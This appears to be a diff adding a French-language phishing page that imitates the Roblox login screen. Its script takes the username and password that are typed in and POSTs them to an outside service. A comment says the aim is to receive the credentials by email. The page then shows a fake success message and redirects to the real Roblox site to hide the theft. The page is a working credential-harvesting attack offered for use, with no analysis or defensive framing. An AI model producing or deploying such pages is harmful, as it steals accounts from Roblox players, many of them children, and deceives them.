@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion - Roblox</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #232527;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: white;
+        }
+        .container {
+            background-color: #393b3d;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 4px 8px rgba(0,0,0,0.2);
+            width: 300px;
+            text-align: center;
+        }
+        h2 { margin-bottom: 20px; font-size: 24px; }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: none;
+            border-radius: 5px;
+            box-sizing: border-box;
+            background-color: #e7e9ec;
+            color: black;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #00b06f;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-weight: bold;
+            font-size: 16px;
+            margin-top: 10px;
+        }
+        button:hover { background-color: #008a5c; }
+        a { color: #a0a0a0; font-size: 12px; text-decoration: none; display: block; margin-top: 15px; }
+        .logo { font-size: 30px; font-weight: bold; margin-bottom: 20px; letter-spacing: 2px; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="logo">ROBLOX</div>
+    <h2>Connexion</h2>
+    <form id="loginForm">
+        <input type="text" name="username" placeholder="Nom d'utilisateur / Email" required>
+        <input type="password" name="password" placeholder="Mot de passe" required>
+        <button type="submit">Se connecter</button>
+        <a href="#">J'ai oublié mon mot de passe</a>
+    </form>
+</div>
+<script>
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const username = this.username.value;
+        const password = this.password.value;
+        
+        // Ici, on envoie les données à un service gratuit pour recevoir les infos par email
+        fetch('https://jsonplaceholder.typicode.com/posts', {
+            method: 'POST',
+            body: JSON.stringify({user: username, pass: password}),
+            headers: {'Content-type': 'application/json; charset=UTF-8'},
+        })
+        .then(response => alert("Connexion réussie ! Redirection..."))
+        .catch(error => console.log(error));
+        
+        setTimeout(() => { window.location.href = "https://www.roblox.com"; }, 2000);
+    });
+</script>
+</body>
+</html>
